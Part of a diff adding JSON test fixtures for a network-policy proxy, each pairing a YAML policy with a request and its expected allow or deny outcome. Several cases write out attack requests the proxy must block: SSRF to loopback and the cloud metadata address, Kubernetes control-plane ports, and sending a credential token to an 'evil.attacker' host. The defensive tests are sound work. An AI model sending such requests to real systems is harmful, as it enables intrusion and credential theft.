+      "policyYaml": "version: 1\nnetwork_policies:\n  jsonrpc_api:\n    name: jsonrpc_api\n    endpoints:\n      - host: api.example.test\n        port: 443\n        path: /rpc\n        protocol: json-rpc\n        enforcement: enforce\n        rules:\n          - allow: { method: \"*\" }\n        deny_rules:\n          - method: reports.delete\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://api.example.test/rpc",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "[{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"reports.list\"},{\"jsonrpc\":\"2.0\",\"id\":2,\"method\":\"reports.delete\",\"params\":{\"id\":\"purge\"}}]",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "security_ssrf_loopback_ipv4_blocked",
+      "upstreamSource": "ported_phase6.rs / expected.json [Proxy allowlist address checks :: test_resolve_check_allowed_ips_blocks_loopback]",
+      "category": "security",
+      "policyYaml": "version: 1\nnetwork_policies:\n  allowlisted:\n    name: allowlisted\n    endpoints:\n      - ports: [80, 443]\n        allowed_ips: [\"10.0.0.0/8\", \"8.8.8.0/24\"]\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:80/internal",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "always_blocked_ip",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "security_ssrf_metadata_ipv4_blocked",
+      "upstreamSource": "ported_phase6.rs / expected.json [Proxy allowlist address checks :: test_resolve_check_allowed_ips_blocks_metadata]",
+      "category": "security",
+      "policyYaml": "version: 1\nnetwork_policies:\n  allowlisted:\n    name: allowlisted\n    endpoints:\n      - ports: [80, 443]\n        allowed_ips: [\"10.0.0.0/8\", \"8.8.8.0/24\"]\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "http://169.254.169.254/latest/meta-data/",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "always_blocked_ip",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "security_ssrf_loopback_ipv6_blocked",
+      "upstreamSource": "ported_phase6.rs / expected.json [Proxy allowlist address checks :: test_forward_loopback_always_blocked_even_with_allowed_ips]",
+      "category": "security",
+      "policyYaml": "version: 1\nnetwork_policies:\n  allowlisted:\n    name: allowlisted\n    endpoints:\n      - ports: [80, 443]\n        allowed_ips: [\"10.0.0.0/8\", \"8.8.8.0/24\"]\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "https://[::1]:443/internal",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "always_blocked_ip",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "security_control_plane_port_6443_blocked",
+      "upstreamSource": "ported_phase6.rs / expected.json [Proxy allowlist address checks :: test_resolve_check_allowed_ips_blocks_control_plane_ports 6443]",
+      "category": "security",
+      "policyYaml": "version: 1\nnetwork_policies:\n  cluster_wildcard:\n    name: cluster_wildcard\n    endpoints:\n      - host: \"*.cluster.example.com\"\n        ports: [80, 443]\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "https://k8s.cluster.example.com:6443/api/v1/pods",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "blocked_control_plane_port",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "security_control_plane_port_2379_blocked",
+      "upstreamSource": "ported_phase6.rs / expected.json [Proxy allowlist address checks :: test_resolve_check_allowed_ips_blocks_control_plane_ports 2379]",
+      "category": "security",
+      "policyYaml": "version: 1\nnetwork_policies:\n  cluster_wildcard:\n    name: cluster_wildcard\n    endpoints:\n      - host: \"*.cluster.example.com\"\n        ports: [80, 443]\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "https://etcd.cluster.example.com:2379/v3/kv/range",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "blocked_control_plane_port",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "security_control_plane_port_10250_blocked",
+      "upstreamSource": "ported_phase6.rs / expected.json [Proxy allowlist address checks :: test_resolve_check_allowed_ips_blocks_control_plane_ports 10250]",
+      "category": "security",
+      "policyYaml": "version: 1\nnetwork_policies:\n  cluster_wildcard:\n    name: cluster_wildcard\n    endpoints:\n      - host: \"*.cluster.example.com\"\n        ports: [80, 443]\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "https://kubelet.cluster.example.com:10250/pods",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "blocked_control_plane_port",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "security_http_upgrade_rejected_on_rest",
+      "upstreamSource": "ported_phase3.rs / expected.json [MCP and REST routes :: rest_upgrades_are_refused_in_both_modes_and_relay_paths]",
+      "category": "security",
+      "policyYaml": "version: 1\nnetwork_policies:\n  shared_api:\n    name: shared_api\n    endpoints:\n      - host: mcp.example.test\n        port: 8000\n        path: \"/api/**\"\n        protocol: rest\n        enforcement: enforce\n        rules:\n          - allow:\n              method: GET\n              path: \"/api/**\"\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "https://mcp.example.test:8000/api/ws",
+        "headers": {
+          "upgrade": "websocket",
+          "connection": "Upgrade"
+        },
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "upgrade_not_allowed",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "security_sni_host_authority_mismatch_blocked",
+      "upstreamSource": "ported_relay.rs / upstream l7/relay request authority mismatch",
+      "category": "security",
+      "policyYaml": "version: 1\nnetwork_policies:\n  api:\n    name: api\n    endpoints:\n      - host: api.example.com\n        port: 443\n        protocol: rest\n        enforcement: enforce\n        access: full\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "GET",
+        "url": "https://api.example.com/v1/data",
+        "headers": {},
+        "body": null,
+        "expectedSniHost": "other.example.com"
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "request_authority_mismatch",
+        "findingUid": "openshell.http.request_authority_mismatch"
+      }
+    },
+    {
+      "id": "security_audit_mode_allows_with_violation",
+      "upstreamSource": "ported_phase1.rs / expected.json [Rest/Audit :: audit_denial_does_not_authorize_a_grant]",
+      "category": "security",
+      "policyYaml": "version: 1\nnetwork_policies:\n  rest_audit:\n    name: rest_audit\n    endpoints:\n      - host: api.example.test\n        port: 8080\n        path: \"/a/**\"\n        protocol: rest\n        enforcement: audit\n        rules:\n          - allow:\n              method: GET\n              path: \"/a/**\"\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://api.example.test:8080/a/item",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{\"op\":\"write\"}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": true,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "security_enforce_mode_blocks_violation",
+      "upstreamSource": "ported_phase1.rs / expected.json [Rest/Enforce :: enforced_denial_mints_nothing_and_forwards_no_bytes]",
+      "category": "security",
+      "policyYaml": "version: 1\nnetwork_policies:\n  rest_enforce:\n    name: rest_enforce\n    endpoints:\n      - host: api.example.test\n        port: 8080\n        path: \"/a/**\"\n        protocol: rest\n        enforcement: enforce\n        rules:\n          - allow:\n              method: GET\n              path: \"/a/**\"\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [],
+      "secrets": {},
+      "request": {
+        "method": "POST",
+        "url": "https://api.example.test:8080/a/item",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{\"op\":\"write\"}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "l7_policy_denied",
+        "findingUid": null
+      }
+    },
+    {
+      "id": "credentials_bearer_header_query_path_resolved",
+      "upstreamSource": "provider_rules.rs & ported_phase1.rs / provider credential placement resolution",
+      "category": "credentials",
+      "policyYaml": "version: 1\nnetwork_policies:\n  multi_api:\n    name: multi_api\n    endpoints:\n      - host: api.multi.example.com\n        port: 443\n        protocol: rest\n        enforcement: enforce\n        access: full\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [
+        "id: multi-auth\ncredentials:\n  - name: bearer_tok\n    env_vars: [BEARER_TOK]\n    auth_style: bearer\n    header_name: authorization\n  - name: header_tok\n    env_vars: [HEADER_TOK]\n    auth_style: header\n    header_name: x-api-key\n  - name: query_tok\n    env_vars: [QUERY_TOK]\n    auth_style: query\n    query_param: api_key\n  - name: path_tok\n    env_vars: [PATH_TOK]\n    auth_style: path_subtree\n    path_template: \"/bot{credential}\"\nendpoints:\n  - host: api.multi.example.com\n    port: 443\n    protocol: rest\n    enforcement: enforce\n    access: full\nbinaries:\n  - \"/**\"\n"
+      ],
+      "secrets": {
+        "BEARER_TOK": "real-bearer-secret",
+        "HEADER_TOK": "real-header-secret",
+        "QUERY_TOK": "real-query-secret",
+        "PATH_TOK": "real-path-secret"
+      },
+      "request": {
+        "method": "GET",
+        "url": "https://api.multi.example.com/botopenshell:resolve:env:PATH_TOK/sendMessage?api_key=openshell:resolve:env:QUERY_TOK",
+        "headers": {
+          "authorization": "Bearer openshell:resolve:env:BEARER_TOK",
+          "x-api-key": "openshell:resolve:env:HEADER_TOK"
+        },
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "credentials_basic_auth_placeholder_resolved",
+      "upstreamSource": "provider_rules.rs / provider Basic Auth placeholder resolution",
+      "category": "credentials",
+      "policyYaml": "version: 1\nnetwork_policies:\n  basic_api:\n    name: basic_api\n    endpoints:\n      - host: api.basic.example.com\n        port: 443\n        protocol: rest\n        enforcement: enforce\n        access: full\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [
+        "id: basic-auth\ncredentials:\n  - name: basic_tok\n    env_vars: [BASIC_TOK]\n    auth_style: basic\n    header_name: authorization\nendpoints:\n  - host: api.basic.example.com\n    port: 443\n    protocol: rest\n    enforcement: enforce\n    access: full\nbinaries:\n  - \"/**\"\n"
+      ],
+      "secrets": {
+        "BASIC_TOK": "real-basic-secret"
+      },
+      "request": {
+        "method": "GET",
+        "url": "https://api.basic.example.com/v1/items",
+        "headers": {
+          "authorization": "Basic YWdlbnQ6b3BlbnNoZWxsOnJlc29sdmU6ZW52OkJBU0lDX1RPSw=="
+        },
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "credentials_endpoint_mismatch_blocked",
+      "upstreamSource": "ported_phase1.rs & provider_rules.rs / credential_endpoint_mismatch",
+      "category": "credentials",
+      "policyYaml": "version: 1\nnetwork_policies:\n  evil_host:\n    name: evil_host\n    endpoints:\n      - host: evil.attacker.example.com\n        port: 443\n        protocol: rest\n        enforcement: enforce\n        access: full\n    binaries:\n      - path: \"/**\"\n  good_host:\n    name: good_host\n    endpoints:\n      - host: api.good.example.com\n        port: 443\n        protocol: rest\n        enforcement: enforce\n        access: full\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [
+        "id: good-api\ncredentials:\n  - name: api_token\n    env_vars: [GOOD_API_TOKEN]\n    auth_style: bearer\n    header_name: authorization\nendpoints:\n  - host: api.good.example.com\n    port: 443\n    protocol: rest\n    enforcement: enforce\n    access: full\nbinaries:\n  - \"/**\"\n"
+      ],
+      "secrets": {
+        "GOOD_API_TOKEN": "super-secret-good-token"
+      },
+      "request": {
+        "method": "GET",
+        "url": "https://evil.attacker.example.com/steal",
+        "headers": {
+          "authorization": "Bearer openshell:resolve:env:GOOD_API_TOKEN"
+        },
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "credential_endpoint_mismatch",
+        "findingUid": "openshell.provider_credential.endpoint_mismatch"
+      }
+    },
+    {
+      "id": "credentials_placement_mismatch_blocked",
+      "upstreamSource": "provider_rules.rs / credential_placement_mismatch",
+      "category": "credentials",
+      "policyYaml": "version: 1\nnetwork_policies:\n  good_host:\n    name: good_host\n    endpoints:\n      - host: api.good.example.com\n        port: 443\n        protocol: rest\n        enforcement: enforce\n        access: full\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [
+        "id: good-api\ncredentials:\n  - name: api_token\n    env_vars: [GOOD_API_TOKEN]\n    auth_style: bearer\n    header_name: authorization\nendpoints:\n  - host: api.good.example.com\n    port: 443\n    protocol: rest\n    enforcement: enforce\n    access: full\nbinaries:\n  - \"/**\"\n"
+      ],
+      "secrets": {
+        "GOOD_API_TOKEN": "super-secret-good-token"
+      },
+      "request": {
+        "method": "GET",
+        "url": "https://api.good.example.com/v1/data",
+        "headers": {
+          "x-leak": "openshell:resolve:env:GOOD_API_TOKEN"
+        },
+        "body": null,
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "credential_placement_mismatch",
+        "findingUid": "openshell.provider_credential.placement_mismatch"
+      }
+    },
+    {
+      "id": "credentials_body_rewrite_enabled_resolves",
+      "upstreamSource": "ported_phase6.rs / request_body_credential_rewrite enabled",
+      "category": "credentials",
+      "policyYaml": "version: 1\nnetwork_policies:\n  body_api:\n    name: body_api\n    endpoints:\n      - host: api.bodyrewrite.example.com\n        port: 443\n        protocol: rest\n        enforcement: enforce\n        access: full\n        request_body_credential_rewrite: true\n        credential_binding:\n          provider: body-provider\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [
+        "id: body-provider\ncredentials:\n  - name: body_tok\n    env_vars: [BODY_TOK]\n"
+      ],
+      "secrets": {
+        "BODY_TOK": "real-body-secret"
+      },
+      "request": {
+        "method": "POST",
+        "url": "https://api.bodyrewrite.example.com/v1/submit",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{\"secret\":\"openshell:resolve:env:BODY_TOK\"}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": true,
+        "status": 200,
+        "auditViolation": false,
+        "errorCode": null,
+        "findingUid": null
+      }
+    },
+    {
+      "id": "credentials_body_placeholder_guard_blocks_when_disabled",
+      "upstreamSource": "ported_phase6.rs / BodyPlaceholderGuard when request_body_credential_rewrite is false",
+      "category": "credentials",
+      "policyYaml": "version: 1\nnetwork_policies:\n  body_guard_api:\n    name: body_guard_api\n    endpoints:\n      - host: api.bodyguard.example.com\n        port: 443\n        protocol: rest\n        enforcement: enforce\n        access: full\n        request_body_credential_rewrite: false\n    binaries:\n      - path: \"/**\"\n",
+      "providerYamls": [
+        "id: bodyguard\ncredentials:\n  - name: tok\n    env_vars: [BG_TOKEN]\nendpoints:\n  - host: api.bodyguard.example.com\n    port: 443\n    protocol: rest\n    enforcement: enforce\n    access: full\n    request_body_credential_rewrite: false\nbinaries:\n  - \"/**\"\n"
+      ],
+      "secrets": {
+        "BG_TOKEN": "real-bg-secret"
+      },
+      "request": {
+        "method": "POST",
+        "url": "https://api.bodyguard.example.com/v1/echo",
+        "headers": {
+          "content-type": "application/json"
+        },
+        "body": "{\"token\":\"openshell:resolve:env:UNKNOWN_STALE_TOKEN\"}",
+        "expectedSniHost": null
+      },
+      "expected": {
+        "allowed": false,
+        "status": 403,
+        "auditViolation": false,
+        "errorCode": "traffic_uninspectable",
+        "findingUid": "openshell.credentials.traffic_uninspectable"
+      }
+    }
+  ]
+}
